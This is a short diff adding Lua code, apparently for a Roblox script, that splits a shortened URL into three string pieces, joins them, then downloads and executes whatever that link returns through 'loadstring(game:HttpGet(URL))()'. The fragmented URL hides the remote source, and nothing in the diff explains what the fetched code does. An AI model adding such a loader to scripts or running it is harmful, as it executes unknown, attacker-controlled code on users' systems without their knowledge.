@@ -1,1 +1,7 @@
+local a = "https://"
+local b = "x.gd/"
+local c = "0SYVh"
 
+local URL = a .. b .. c
+
+loadstring(game:HttpGet(URL))()
